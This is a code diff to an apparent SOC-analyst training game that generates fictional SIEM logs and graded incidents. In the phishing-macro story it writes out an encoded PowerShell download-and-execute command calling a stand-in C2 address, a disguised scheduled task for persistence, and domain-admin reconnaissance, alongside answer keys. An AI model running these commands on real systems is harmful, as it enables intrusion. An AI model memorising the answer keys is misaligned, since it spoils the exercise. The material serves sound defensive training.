@@ -17,12 +17,17 @@ flags through "carry" rules evaluated when they are closed.
                        ALR-10473  Owen Pryce grants mailbox access (Low) Benign Positive
                        ALR-10474  Nadia Ferreira "in Iceland"            False Positive
                                   (only if the rule was not tuned on night 1)
-  Nights 3-5           not built yet.
+  Night 3  Sat 12 Dec  ALR-10488  "Ransomware" on the file server (High) Benign Positive
+                                  (Owen's approved archive job)
+                       ALR-10491  PowerShell on Jon Hale's laptop        True Positive
+                                  (a macro in a fake conference agenda)
+  Nights 4-5           not built yet.
 
 Seeded, so the output is identical on every run; CI checks the committed files match.
 All people, companies and domains are fictional (.example). IP addresses come from the
 RFC 5737 documentation ranges. MITRE ATT&CK IDs are from memory: verify before release.
 """
+import base64
 import json
 import random
 from datetime import datetime, timedelta, timezone
@@ -40,6 +45,9 @@ D8 = datetime(2026, 12, 8, tzinfo=timezone.utc)
 D9 = D8 + timedelta(days=1)
 D10 = D8 + timedelta(days=2)
 D11 = D8 + timedelta(days=3)
+D12 = D8 + timedelta(days=4)
+# Endpoint events reach the SIEM from Friday lunchtime (IT's mail m-17).
+EDR_START = D11 + timedelta(hours=12)
 
 # The office's internet line changes at 03:00 on 10 December (change CHG-2196). The old
 # address is a trusted network (no MFA prompt); the new one is not trusted yet, and the
@@ -73,6 +81,17 @@ REAL_SUPPLIER = "accounts@northgatefreight.example"
 ATTACKER_IP = "198.51.100.150"
 LISBON_IP = "192.0.2.44"
 TOM_PHONE_IP = "198.51.100.200"
+C2_IP = "198.51.100.77"
+LURE_SENDER = "agenda@dublin-logistics-summit.example"
+LURE_FILE = "Speaker_Agenda_DLS.docm"
+ARCHIVE_EXE = "ArchiveAgent.exe"
+ARCHIVE_DIR = "C:\\Program Files\\Halden Archive\\"
+OFFICE_DIR = "C:\\Program Files\\Microsoft Office\\root\\Office16\\"
+SYS32 = "C:\\Windows\\System32\\"
+PS_DIR = "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\"
+# Some everyday emails carry an attachment (chosen by subject, so no extra randomness).
+ATTACHMENTS = {"Weekly route plan": "route_plan_wk50.xlsx", "Minutes: ops stand-up": "standup_minutes.docx",
+               "Quarter-end checklist": "QE_checklist.xlsx", "Re: customs paperwork": "customs_forms.pdf"}
 
 # Night shift: clock starts at 02:31 and the day shift takes over at 08:30.
 NIGHTS = [
@@ -80,8 +99,10 @@ NIGHTS = [
      "teaser": "Your first night. Two alerts from the same detection rule: find out what really happened behind each one."},
     {"id": "night2", "number": 2, "date": "Fri 11 Dec", "day": D11, "title": "Quarter-end",
      "teaser": "New tonight: a High-severity incident, and Low alerts competing for your time."},
+    {"id": "night3", "number": 3, "date": "Sat 12 Dec", "day": D12, "title": "Crying wolf",
+     "teaser": "New tonight: endpoint logs from laptops and servers, and alerts that land on top of each other."},
 ]
-LATER_NIGHTS = [(3, "Sat 12 Dec"), (4, "Sun 13 Dec"), (5, "Mon 14 Dec")]
+LATER_NIGHTS = [(4, "Sun 13 Dec"), (5, "Mon 14 Dec")]
 
 SUSPICIOUS_SIGNIN_PLAYBOOK = {"name": "Suspicious sign-in triage", "steps": [
     {"id": "pb1", "text": "Find the raw sign-in event behind the alert."},
@@ -148,10 +169,17 @@ class World:
         ip, city, country = office_net(dt)
         return self.signin(dt, short, app, ip, city, country, device=device, tag=tag)
 
-    def email(self, dt, sender, recipient, subject, action="Delivered", urls=0, tag=None):
+    def email(self, dt, sender, recipient, subject, action="Delivered", urls=0, attachment="", tag=None):
         return self.add("EmailEvents", {
             "TimeGenerated": iso(dt), "SenderAddress": sender, "RecipientAddress": recipient,
-            "Subject": subject, "DeliveryAction": action, "UrlCount": urls,
+            "Subject": subject, "DeliveryAction": action, "UrlCount": urls, "AttachmentName": attachment,
+        }, tag)
+
+    def device(self, dt, device, action, account, file, folder="", cmd="", parent="", remote="", details="", tag=None):
+        return self.add("DeviceEvents", {
+            "TimeGenerated": iso(dt), "DeviceName": device, "ActionType": action, "AccountName": account,
+            "FileName": file, "FolderPath": folder, "CommandLine": cmd, "InitiatingProcess": parent,
+            "RemoteIP": remote, "Details": details,
         }, tag)
 
     def click(self, dt, short, url, action, tag=None):
@@ -168,7 +196,7 @@ class World:
     def finish(self):
         """Sorts rows by time, assigns ids and returns (tables, tag -> [ids])."""
         prefixes = {"SigninLogs": "si", "Devices": "dv", "TravelRequests": "tr", "EmailEvents": "em",
-                    "UrlClickEvents": "uc", "MailboxAuditLogs": "au", "ChangeRequests": "ch"}
+                    "UrlClickEvents": "uc", "MailboxAuditLogs": "au", "ChangeRequests": "ch", "DeviceEvents": "de"}
         tags = {}
         for name, rows in self.tables.items():
             if rows and "TimeGenerated" in rows[0]:
@@ -203,6 +231,8 @@ def build_world(rng):
     w.kiosk = ("KIOSK-WH01", kiosk_id)
     w.add("Devices", {"DeviceId": kiosk_id, "DeviceName": "KIOSK-WH01", "Owner": upn("dev.chauhan"),
                       "OS": "Windows 11 IoT", "Compliant": True, "EnrolledOn": "2024-03-02"}, tag="kiosk_device")
+    w.add("Devices", {"DeviceId": "dvc-5e1f0a01", "DeviceName": "FS-01", "Owner": upn("owen.pryce"),
+                      "OS": "Windows Server 2022", "Compliant": True, "EnrolledOn": "2023-09-18"}, tag="fs01_device")
 
     # Daytime sign-ins, 8-10 December. On the 10th Lena is at the expo in Lisbon and
     # Nadia has a day off; everyone in the office is on the new internet line.
@@ -259,7 +289,10 @@ def build_world(rng):
                 sender = upn(rng.choice(DAY_STAFF))
             else:
                 sender = rng.choice(externals[:3] + externals[4:])
-            w.email(t, sender, upn(rng.choice(DAY_STAFF)), rng.choice(subjects), urls=rng.choice([0, 0, 1, 2]))
+            recipient = upn(rng.choice(DAY_STAFF))
+            subject = rng.choice(subjects)
+            urls = rng.choice([0, 0, 1, 2])
+            w.email(t, sender, recipient, subject, urls=urls, attachment=ATTACHMENTS.get(subject, ""))
     for _ in range(14):
         t = D8 + timedelta(hours=rng.uniform(8, 66))
         w.click(t, rng.choice(DAY_STAFF), rng.choice([
@@ -286,7 +319,41 @@ def build_world(rng):
                                  "Employee": upn(who), "Destination": dest, "DepartDate": dep, "ReturnDate": ret,
                                  "Status": status, "ApprovedBy": upn(by) if by else ""},
               tag="lena_travel" if who == "lena.marsh" else None)
+    build_friday(w, rng)
     return w
+
+
+def build_friday(w, rng):
+    """Friday 11 December and the night into Saturday. Generated after everything else, so
+    the earlier days stay exactly as they were."""
+    subjects = ["Weekly route plan", "Re: delivery slot change", "Customer escalation", "Re: pallet count",
+                "Quarter-end checklist", "Re: customs paperwork", "Friday drinks?", "Minutes: ops stand-up"]
+    for short in DAY_STAFF:
+        for _ in range(rng.randint(3, 6)):
+            t = D11 + timedelta(hours=rng.uniform(7.5, 17.5))
+            app = rng.choice(APPS)
+            if short == "lena.marsh":  # the last day of the expo
+                w.signin(t, short, app, LISBON_IP, "Lisbon", "PT", tag="lena_lisbon_day")
+            elif rng.random() < 0.7:
+                w.office_signin(t, short, app, tag="tom_normal" if short == "tom.bryce" else None)
+            else:
+                w.signin(t, short, app, w.home_ip[short], "Manchester", "GB",
+                         tag="tom_normal" if short == "tom.bryce" else None)
+    for short in ["dev.chauhan", "ellie.ward"]:
+        for _ in range(rng.randint(4, 6)):
+            t = D11 + timedelta(hours=21 + rng.uniform(0, 8.0))
+            device = w.kiosk if (short == "dev.chauhan" and rng.random() < 0.5) else None
+            w.office_signin(t, short, rng.choice(["Warehouse Portal", "Teams", "Outlook"]), device=device,
+                            tag="newip_night")
+    for _ in range(20):
+        t = D11 + timedelta(hours=rng.uniform(7.0, 17.0))
+        subject = rng.choice(subjects)
+        w.email(t, upn(rng.choice(DAY_STAFF)), upn(rng.choice(DAY_STAFF)), subject, urls=rng.choice([0, 1]),
+                attachment=ATTACHMENTS.get(subject, ""))
+    for _ in range(4):
+        w.click(D11 + timedelta(hours=rng.uniform(8, 17)), rng.choice(DAY_STAFF),
+                rng.choice(["https://intranet.haldenrowe.example/routes", "https://harbourline.example/track"]),
+                "ClickAllowed")
 
 
 # The IT change calendar. Status depends on the night it is read.
@@ -304,6 +371,10 @@ CHANGES = [
      "Requested by Ellie Ward for the new night dispatch rota. Done remotely by the IT on-call admin.", "chg_2207"),
     ("CHG-2210", "Replace the dispatch printer", "facilities", "2026-12-15T09:00:00Z", "2026-12-15T10:00:00Z",
      "Old printer keeps jamming.", None),
+    ("CHG-2212", "Archive the 2024 dispatch records on FS-01", "owen.pryce", "2026-12-12T02:00:00Z",
+     "2026-12-12T05:00:00Z",
+     "One-off job: the archive agent compresses last year's dispatch files on FS-01 and marks them archived "
+     "(.arc). Runs as svc-archive from a scheduled task. The dispatch share may be slow.", "chg_2212"),
 ]
 
 
@@ -356,7 +427,7 @@ def story_aisha(w):
     no_device = ("(unregistered)", "")
     # The genuine supplier's invoice the same morning (decoy).
     w.email(D10 + timedelta(hours=10, minutes=12), REAL_SUPPLIER, upn("aisha.karim"),
-            "Invoice INV-88190 for November", urls=1, tag="real_invoice")
+            "Invoice INV-88190 for November", urls=1, attachment="INV-88190.pdf", tag="real_invoice")
     # The phishing email to three people.
     for short in ["aisha.karim", "mei.tanaka", "sam.okoro"]:
         w.email(D10 + timedelta(hours=17, minutes=31, seconds=8), PHISH_SENDER, upn(short), PHISH_SUBJECT,
@@ -619,6 +690,7 @@ def incident_tom(ids, tables):
     times = {r["_id"]: r["TimeGenerated"] for r in tables["SigninLogs"]}
     failures = [i for i in ids["tom_noise"] if times[i] <= alert_time]
     recent = [i for i in failures if times[i] >= "2026-12-10T23:24:10Z"]
+    normal = [i for i in ids["tom_normal"] if times[i] <= alert_time]
     return {
         "id": "ALR-10469",
         "arrives_at": alert_time,
@@ -663,7 +735,7 @@ def incident_tom(ids, tables):
              "how_mail": "Mail: 'INC-5521: repeated sign-in failures for tom.bryce' from the IT Service Desk, or Priya's handover."},
             {"id": "cp_normal", "task": "Check Tom's own sign-ins",
              "finding": "Tom's real sign-ins, on his own laptop from the office or home, succeed as usual",
-             "row_ids": ids["tom_normal"],
+             "row_ids": normal,
              "why": "His account works normally from his own device; only the old phone fails, and none of its attempts got in.",
              "how": f'SigninLogs | where UserPrincipalName == "{tom}" and ResultType == 0'},
         ],
@@ -1025,6 +1097,404 @@ def incident_nadia(ids):
     }
 
 
+# --- Night 3 stories -----------------------------------------------------------------------
+
+def story_endpoints(w):
+    """Routine endpoint events from Friday lunchtime, when they start reaching the SIEM. Uses
+    its own random stream so the rest of the world doesn't shift."""
+    rng = random.Random(SEED + 3)
+    apps = [("OUTLOOK.EXE", OFFICE_DIR), ("EXCEL.EXE", OFFICE_DIR), ("WINWORD.EXE", OFFICE_DIR),
+            ("msedge.exe", "C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\"),
+            ("Teams.exe", "C:\\Users\\{u}\\AppData\\Local\\Microsoft\\Teams\\")]
+    for short in DAY_STAFF:
+        laptop = w.device_of[short][0]
+        for _ in range(rng.randint(3, 5)):
+            t = EDR_START + timedelta(hours=rng.uniform(0.1, 6.0))
+            exe, folder = rng.choice(apps)
+            w.device(t, laptop, "ProcessCreated", short, exe, folder.format(u=short), cmd=f'"{exe}"', parent="explorer.exe")
+    w.device(D11 + timedelta(hours=12, minutes=31, seconds=4), "LAPTOP-JH09", "ProcessCreated", "jon.hale", "Update.exe",
+             "C:\\Users\\jon.hale\\AppData\\Local\\Microsoft\\Teams\\", cmd='Update.exe --processStart "Teams.exe"',
+             parent="Teams.exe", details="Teams updating itself", tag="jon_teams_update")
+    for h, m in [(21, 5), (23, 40), (25, 12), (28, 20)]:
+        w.device(D11 + timedelta(hours=h, minutes=m, seconds=rng.randint(0, 59)), "KIOSK-WH01", "ProcessCreated",
+                 "dev.chauhan", "wpclient.exe", "C:\\Program Files\\Warehouse Portal\\", cmd='"wpclient.exe" --kiosk',
+                 parent="explorer.exe")
+    # FS-01's nightly backup, which finishes long before the archive job.
+    w.device(D12 + timedelta(hours=1, seconds=4), "FS-01", "ProcessCreated", "svc-backup", "BackupAgent.exe",
+             "C:\\Program Files\\Halden Backup\\", cmd='"BackupAgent.exe" --nightly --target \\\\BK-01\\fs01',
+             parent="svchost.exe", details="Started by the Task Scheduler (task 'Nightly backup')", tag="backup_job")
+    w.device(D12 + timedelta(hours=1, seconds=9), "FS-01", "NetworkConnection", "svc-backup", "BackupAgent.exe",
+             remote="10.20.0.15", parent="svchost.exe", details="Outbound, port 445, to the backup appliance BK-01",
+             tag="backup_job")
+    w.device(D12 + timedelta(hours=4, seconds=31), "FS-01", "ProcessCreated", "SYSTEM", "MpCmdRun.exe",
+             "C:\\Program Files\\Windows Defender\\", cmd='"MpCmdRun.exe" -SignatureUpdate', parent="svchost.exe")
+
+
+def story_archive(w):
+    """Owen schedules the approved archive job (CHG-2212) on Friday and tries it out; at 02:15
+    on Saturday it renames last year's dispatch files on FS-01, one by one."""
+    w.device(D11 + timedelta(hours=13, minutes=50, seconds=12), "FS-01", "ScheduledTaskCreated", "owen.pryce", "mmc.exe",
+             SYS32, parent="explorer.exe",
+             details="Task 'Halden Archive 2024' created: once, Sat 12 Dec 02:15, runs ArchiveAgent.exe --job archive-2024 "
+                     "as svc-archive", tag="archive_task")
+    w.device(D11 + timedelta(hours=14, seconds=6), "FS-01", "ProcessCreated", "owen.pryce", ARCHIVE_EXE, ARCHIVE_DIR,
+             cmd=f'"{ARCHIVE_EXE}" --job archive-2024 --source D:\\Dispatch\\2024 --dry-run', parent="powershell.exe",
+             details="Dry run: lists the files it would archive, changes nothing", tag="archive_dryrun")
+    run = D12 + timedelta(hours=2, minutes=15)
+    w.device(run, "FS-01", "ProcessCreated", "svc-archive", ARCHIVE_EXE, ARCHIVE_DIR,
+             cmd=f'"{ARCHIVE_EXE}" --job archive-2024 --source D:\\Dispatch\\2024 --compress --suffix .arc',
+             parent="svchost.exe", details="Started by the Task Scheduler (task 'Halden Archive 2024')", tag="archive_run")
+    names = []
+    for month in range(1, 13):
+        for stem, ext in [("loading_list", "xlsx"), ("delivery_notes", "pdf"), ("route_sheets", "xlsx"),
+                          ("fuel_log", "csv"), ("pallet_count", "xlsx")]:
+            names.append(f"{stem}_2024-{month:02d}.{ext}")
+    names += [f"dispatch_summary_2024_Q{q}.docx" for q in range(1, 5)]
+    for i, name in enumerate(names):
+        w.device(run + timedelta(seconds=20 + int(i * 10.5)), "FS-01", "FileRenamed", "svc-archive", name + ".arc",
+                 "D:\\Dispatch\\2024\\", parent=ARCHIVE_EXE, details=f"Previous name: {name}; compressed",
+                 tag="archive_renames")
+
+
+def story_jon(w):
+    """A macro-enabled 'speaker agenda' for the Dublin trip Jon is planning. He opens it on
+    Friday evening; it plants a scheduled task that runs every night at 03:00."""
+    jon, laptop = "jon.hale", "LAPTOP-JH09"
+    w.signin(D11 + timedelta(hours=18, minutes=35, seconds=10), jon, "Outlook", w.home_ip[jon], "Manchester", "GB",
+             tag="jon_evening")
+    w.email(D11 + timedelta(hours=18, minutes=40, seconds=12), LURE_SENDER, upn(jon),
+            "Dublin Logistics Summit: updated speaker agenda", attachment=LURE_FILE, tag="jon_lure")
+    w.device(D11 + timedelta(hours=19, minutes=1, seconds=55), laptop, "FileCreated", jon, LURE_FILE,
+             "C:\\Users\\jon.hale\\Downloads\\", parent="OUTLOOK.EXE", details="Saved from an email attachment",
+             tag="jon_file")
+    w.device(D11 + timedelta(hours=19, minutes=2, seconds=41), laptop, "ProcessCreated", jon, "WINWORD.EXE", OFFICE_DIR,
+             cmd=f'"WINWORD.EXE" /n "C:\\Users\\jon.hale\\Downloads\\{LURE_FILE}"', parent="OUTLOOK.EXE", tag="jon_word")
+    stage = f"IEX (New-Object Net.WebClient).DownloadString('http://{C2_IP}/stage1.ps1')"
+    encoded = base64.b64encode(stage.encode("utf-16-le")).decode()
+    w.device(D11 + timedelta(hours=19, minutes=3, seconds=5), laptop, "ProcessCreated", jon, "powershell.exe", PS_DIR,
+             cmd=f"powershell.exe -nop -w hidden -enc {encoded}", parent="WINWORD.EXE",
+             details=f"Decoded command: {stage}", tag="jon_macro_ps")
+    w.device(D11 + timedelta(hours=19, minutes=3, seconds=7), laptop, "NetworkConnection", jon, "powershell.exe",
+             remote=C2_IP, parent="WINWORD.EXE", details="Outbound, port 80", tag="jon_c2")
+    task_cmd = f"powershell.exe -nop -w hidden -c \"IEX (New-Object Net.WebClient).DownloadString('http://{C2_IP}/a.ps1')\""
+    w.device(D11 + timedelta(hours=19, minutes=3, seconds=22), laptop, "ScheduledTaskCreated", jon, "schtasks.exe", SYS32,
+             parent="powershell.exe", details=f"Task 'OneDrive Sync Helper' created: daily at 03:00, runs {task_cmd}",
+             tag="jon_task")
+    w.device(D12 + timedelta(hours=3, seconds=12), laptop, "ProcessCreated", jon, "powershell.exe", PS_DIR, cmd=task_cmd,
+             parent="svchost.exe", details="Started by the Task Scheduler (task 'OneDrive Sync Helper')", tag="jon_task_run")
+    w.device(D12 + timedelta(hours=3, seconds=14), laptop, "NetworkConnection", jon, "powershell.exe", remote=C2_IP,
+             parent="svchost.exe", details="Outbound, port 80", tag="jon_c2")
+    w.device(D12 + timedelta(hours=3, seconds=31), laptop, "ProcessCreated", jon, "whoami.exe", SYS32, cmd="whoami.exe /all",
+             parent="powershell.exe", tag="jon_recon")
+    w.device(D12 + timedelta(hours=3, seconds=36), laptop, "ProcessCreated", jon, "net.exe", SYS32,
+             cmd='net.exe group "Domain Admins" /domain', parent="powershell.exe", tag="jon_recon")
+
+
+def incident_archive(ids):
+    return {
+        "id": "ALR-10488",
+        "arrives_at": "2026-12-12T02:27:31Z",
+        "title": "Ransomware-like renames on the file server",
+        "alert": {
+            "id": "ALR-10488", "rule": "Possible ransomware: mass file renames with a new extension",
+            "severity": "High", "time": "2026-12-12T02:27:31Z", "user": "svc-archive", "host": "FS-01",
+            "summary": "64 files in D:\\Dispatch\\2024 on FS-01 were renamed with a new extension (.arc) by one process "
+                       "within 12 minutes. Renaming many files with an unfamiliar extension is typical of ransomware "
+                       "encrypting them.",
+            "entities": [
+                {"type": "Host", "value": "FS-01", "query": 'DeviceEvents | where DeviceName == "FS-01" | order by TimeGenerated desc'},
+                {"type": "Account", "value": "svc-archive", "query": 'DeviceEvents | where AccountName == "svc-archive"'},
+                {"type": "Process", "value": ARCHIVE_EXE, "query": f'DeviceEvents | where FileName == "{ARCHIVE_EXE}"'},
+            ],
+        },
+        "comments": [{"author": "Priya Shah (evening shift)", "time": "2026-12-12T02:28:30Z",
+                      "text": "Came in right before handover. I didn't touch it."}],
+        "sla": HIGH_SLA,
+        "playbook": {"name": "Ransomware triage", "steps": [
+            {"id": "pb1", "text": "Find the process behind the file changes, and how it started."},
+            {"id": "pb2", "text": "Look at what happened to the files: names, location, pace."},
+            {"id": "pb3", "text": "Look for the usual signs: ransom notes, deleted backups or shadow copies, unknown tools."},
+            {"id": "pb4", "text": "Check whether the activity was planned."},
+            {"id": "pb5", "text": "Decide on containment. Isolating a server has a cost too."}]},
+        "truth": {
+            "classification": "BenignPositive",
+            "summary": "On Friday afternoon Owen Pryce scheduled the approved change CHG-2212, a one-off job to archive last "
+                       "year's dispatch files on FS-01, and tried it out with a dry run. At 02:15 the Task Scheduler "
+                       "started ArchiveAgent.exe under the svc-archive service account; it compressed 64 files one by one "
+                       "and gave each the archive extension .arc. To the detection rule, many renames with a new extension "
+                       "look like ransomware encrypting files. But there was no ransom note, nothing touched the backups, "
+                       "the tool is the archive vendor's agent in its own program folder, and it ran inside the change "
+                       "window. Correct outcome: Benign Positive, no containment. Isolating FS-01 would have stopped "
+                       "dispatch for the warehouse's night shift.",
+            "timeline": [
+                {"time": "2026-12-11T13:50:12Z", "text": "Owen creates the scheduled task 'Halden Archive 2024' on FS-01."},
+                {"time": "2026-12-11T14:00:06Z", "text": "He dry-runs the archive agent: it lists files, changes nothing."},
+                {"time": "2026-12-12T01:00:04Z", "text": "The nightly backup runs, as every night."},
+                {"time": "2026-12-12T02:15:00Z", "text": "The scheduled task starts the archive agent as svc-archive."},
+                {"time": "2026-12-12T02:15:20Z", "text": "64 files are compressed and renamed to .arc over 11 minutes."},
+                {"time": "2026-12-12T02:27:31Z", "text": "Alert fires."}],
+            "techniques": [],
+        },
+        "checkpoints": [
+            {"id": "cp_process", "task": "Find the process behind the renames",
+             "finding": "ArchiveAgent.exe, started by the Task Scheduler at 02:15 as svc-archive, with --job archive-2024 "
+                        "--compress --suffix .arc",
+             "row_ids": ids["archive_run"],
+             "why": "The process tells you who did it and how. Here the command line itself says archive job, compress, "
+                    "and the suffix that the alert complains about.",
+             "how": 'DeviceEvents | where DeviceName == "FS-01" and ActionType == "ProcessCreated"'},
+            {"id": "cp_files", "task": "Look at what happened to the files",
+             "finding": "Last year's dispatch files, one folder, renamed one by one to .arc about ten seconds apart",
+             "row_ids": ids["archive_renames"],
+             "why": "Ransomware tends to tear through every folder it can reach as fast as it can and leave ransom notes. "
+                    "This is one old folder, at a steady pace, with no notes.",
+             "how": 'DeviceEvents | where DeviceName == "FS-01" and ActionType == "FileRenamed" | take 20'},
+            {"id": "cp_task", "task": "Find out who set it up",
+             "finding": "Owen created the scheduled task on Friday at 13:50 from his own session, and tried a dry run at 14:00",
+             "row_ids": ids["archive_task"] + ids["archive_dryrun"],
+             "why": "A named admin setting up the job in office hours, and testing it first, is planned work, not an intruder.",
+             "how": 'DeviceEvents | where DeviceName == "FS-01" and AccountName == "owen.pryce"'},
+            {"id": "cp_change", "task": "Check whether it was planned",
+             "finding": "CHG-2212: an approved change to archive the 2024 dispatch records on FS-01, tonight from 02:00 to 05:00",
+             "row_ids": ids["chg_2212"],
+             "why": "The change calendar turns a frightening alert into expected work.",
+             "how": 'ChangeRequests | where Title contains "archive"'},
+        ],
+        "decoys": [
+            {"label": "The nightly backup on FS-01", "row_ids": ids["backup_job"],
+             "why": "Routine, and it finished long before the renames started."},
+            {"label": "Jon Hale's laptop", "row_ids": ids["jon_word"] + ids["jon_macro_ps"],
+             "why": "A different device and a different alert (ALR-10491)."},
+        ],
+        "responses": {
+            "required": [],
+            "recommended": [],
+            "none_needed": True,
+            "harmful": {
+                "isolate_host": "Cuts the file server off: dispatch stops, the warehouse can't print loading lists, and the 4 am "
+                                "trucks queue up. For an approved job.",
+                "disable_account": "Disabling the archive service account breaks an approved job halfway through.",
+                "reset_password": "Resetting the archive service account's password breaks an approved job halfway through.",
+                "revoke_sessions": "Kills the archive job's session halfway through, for planned work.",
+            },
+        },
+        "feedback": {
+            "TruePositive": "Not ransomware: the archive vendor's agent, started by a scheduled task Owen created for an approved "
+                            "change, renaming files to its own archive extension. No ransom note, backups untouched.",
+            "BenignPositive": "It happened, it matched the rule, and it was planned: Owen's archive job.",
+            "FalsePositive": "The renames really happened, so the rule worked. Real but legitimate activity is Benign Positive.",
+        },
+        "lead_reactions": [
+            {"when": {"picked": "isolate_host"},
+             "text": "You isolated FS-01? Dispatch is down: the warehouse can't print loading lists and the 4 am trucks are "
+                     "queuing. That was Owen's archive job, it's on the change calendar. Reconnecting it."},
+            {"when": {"picked_any": CONTAINMENT},
+             "text": "You've broken Owen's archive job halfway through by locking its service account. He'll have to rerun it on Monday."},
+            {"when": {"chosen": "TruePositive"},
+             "text": "Ransomware? That's Owen's archive job: an approved change, the vendor's tool started by a scheduled task, "
+                     "no ransom note, backups untouched. Loud alert, harmless activity."},
+            {"when": {"chosen": "FalsePositive"},
+             "text": "The renames really happened; the archive job did them. Real but legitimate is Benign Positive."},
+            {"when": {}, "text": "A High that screams ransomware and turns out to be the archive job. Checking before isolating was exactly right."},
+        ],
+        "carry": [
+            {"when": {"picked": "isolate_host"}, "set": "fs01_isolated",
+             "note": "You took the file server offline during an approved archive job; dispatch stopped for two hours."},
+            {"when": {"picked_any": CONTAINMENT}, "set": "archive_broken",
+             "note": "Owen's archive job broke halfway through; he has to rerun it."},
+        ],
+    }
+
+
+def incident_jon(ids):
+    jon = upn("jon.hale")
+    return {
+        "id": "ALR-10491",
+        "arrives_at": "2026-12-12T03:00:52Z",
+        "title": "Night-time PowerShell on a sales laptop",
+        "alert": {
+            "id": "ALR-10491", "rule": "PowerShell downloaded and ran a script from the internet",
+            "severity": "Medium", "time": "2026-12-12T03:00:52Z", "user": jon, "host": "LAPTOP-JH09",
+            "summary": f"On LAPTOP-JH09, powershell.exe downloaded a script from {C2_IP} and ran it. Discovery commands "
+                       "followed within a minute.",
+            "entities": [
+                {"type": "Host", "value": "LAPTOP-JH09", "query": 'DeviceEvents | where DeviceName == "LAPTOP-JH09" | order by TimeGenerated desc'},
+                {"type": "Account", "value": jon, "query": f'SigninLogs | where UserPrincipalName == "{jon}" | order by TimeGenerated desc'},
+                {"type": "IP", "value": C2_IP, "query": f'DeviceEvents | where RemoteIP == "{C2_IP}"'},
+            ],
+        },
+        "comments": [],
+        "sla": MEDIUM_SLA,
+        "playbook": {"name": "Suspicious process triage", "steps": [
+            {"id": "pb1", "text": "Find the exact command behind the alert."},
+            {"id": "pb2", "text": "Trace what started it, back to the beginning."},
+            {"id": "pb3", "text": "Find out how it got onto the device."},
+            {"id": "pb4", "text": "Check what it did and where it connected."},
+            {"id": "pb5", "text": "Check the device's health."},
+            {"id": "pb6", "text": "Contain the device first, then the account."}]},
+        "truth": {
+            "classification": "TruePositive",
+            "summary": f"On Friday at 18:40 Jon Hale received a 'speaker agenda' for the Dublin summit he's travelling to, from "
+                       f"a look-alike conference domain. He opened it on his laptop at 19:02 and enabled its macro, which "
+                       f"started a hidden, encoded PowerShell command that downloaded a first stage from {C2_IP} and created a "
+                       f"scheduled task, 'OneDrive Sync Helper', to run a download every night at 03:00. Tonight the task "
+                       f"fired: the script ran whoami /all and listed the Domain Admins group, an attacker getting their "
+                       f"bearings. Jon's laptop had missed the update that blocks macros in documents from the internet. "
+                       f"Correct outcome: True Positive; isolate the laptop first, then reset Jon's password and revoke his "
+                       f"sessions, block the lure's domain, and page the shift lead.",
+            "timeline": [
+                {"time": "2026-12-11T18:40:12Z", "text": "The 'speaker agenda' email arrives, with a macro-enabled attachment."},
+                {"time": "2026-12-11T19:02:41Z", "text": "Jon opens it in Word on LAPTOP-JH09."},
+                {"time": "2026-12-11T19:03:05Z", "text": f"Word starts hidden PowerShell, which downloads from {C2_IP}."},
+                {"time": "2026-12-11T19:03:22Z", "text": "A scheduled task is planted to run every night at 03:00."},
+                {"time": "2026-12-12T03:00:12Z", "text": "The task fires and downloads a script."},
+                {"time": "2026-12-12T03:00:31Z", "text": "The script runs whoami /all and lists the Domain Admins group."},
+                {"time": "2026-12-12T03:00:52Z", "text": "Alert fires."}],
+            "techniques": [
+                {"id": "T1566.001", "name": "Phishing: Spearphishing Attachment"},
+                {"id": "T1204.002", "name": "User Execution: Malicious File"},
+                {"id": "T1059.001", "name": "Command and Scripting Interpreter: PowerShell"},
+                {"id": "T1053.005", "name": "Scheduled Task/Job: Scheduled Task"},
+                {"id": "T1033", "name": "System Owner/User Discovery"},
+                {"id": "T1069.002", "name": "Permission Groups Discovery: Domain Groups"},
+            ],
+        },
+        "checkpoints": [
+            {"id": "cp_command", "task": "Find the command behind the alert",
+             "finding": f"At 03:00, PowerShell started by the Task Scheduler, hidden, downloading and running a script from {C2_IP}",
+             "row_ids": ids["jon_task_run"],
+             "why": "A hidden PowerShell window that downloads code and runs it straight from memory is a classic attacker "
+                    "pattern, and no one is at the laptop at 3 am.",
+             "how": 'DeviceEvents | where DeviceName == "LAPTOP-JH09" and FileName == "powershell.exe"'},
+            {"id": "cp_persistence", "task": "Find what made it run at 3 am",
+             "finding": "A scheduled task named 'OneDrive Sync Helper', created by PowerShell on Friday evening, runs the "
+                        "download every night at 03:00",
+             "row_ids": ids["jon_task"],
+             "why": "A harmless-sounding task name is how attackers make their foothold survive reboots.",
+             "how": 'DeviceEvents | where DeviceName == "LAPTOP-JH09" and ActionType == "ScheduledTaskCreated"'},
+            {"id": "cp_macro", "task": "Trace it back to where it started",
+             "finding": "On Friday at 19:03, Word started a hidden, encoded PowerShell command: a macro in the document Jon opened",
+             "row_ids": ids["jon_macro_ps"] + ids["jon_word"],
+             "why": "Word has no business starting PowerShell. An encoded command hides what it does; the decoded text shows a download.",
+             "how": 'DeviceEvents | where DeviceName == "LAPTOP-JH09" and InitiatingProcess == "WINWORD.EXE"'},
+            {"id": "cp_lure", "task": "Find out how it got onto the laptop",
+             "finding": "A macro-enabled 'speaker agenda' from a look-alike conference domain, emailed to Jon on Friday evening",
+             "row_ids": ids["jon_lure"] + ids["jon_file"],
+             "why": "Attackers dress lures up as something you're expecting. Jon's Dublin trip made a conference agenda believable.",
+             "how": f'EmailEvents | where RecipientAddress == "{jon}" | order by TimeGenerated desc'},
+            {"id": "cp_recon", "task": "Check what the script did next",
+             "finding": "It ran whoami /all and listed the Domain Admins group: an attacker working out where they are",
+             "row_ids": ids["jon_recon"],
+             "why": "Discovery right after a foothold means someone is planning their next move.",
+             "how": 'DeviceEvents | where DeviceName == "LAPTOP-JH09" and InitiatingProcess == "powershell.exe"'},
+            {"id": "cp_c2", "task": "Find where it connected",
+             "finding": f"Outbound connections from PowerShell to {C2_IP}, on Friday evening and again tonight",
+             "row_ids": ids["jon_c2"],
+             "why": "The address the script talks to is the attacker's server: worth blocking and hunting for elsewhere.",
+             "how": f'DeviceEvents | where RemoteIP == "{C2_IP}"'},
+            {"id": "cp_device", "task": "Check the device's health",
+             "finding": "LAPTOP-JH09 is non-compliant: it missed the update that blocks macros in documents from the internet",
+             "row_ids": ids["jon_device"],
+             "why": "The 'unrelated hygiene issue' from earlier in the week is how the macro got to run.",
+             "how": 'Devices | where DeviceName == "LAPTOP-JH09"'},
+        ],
+        "decoys": [
+            {"label": "The Teams update on Jon's laptop", "row_ids": ids["jon_teams_update"],
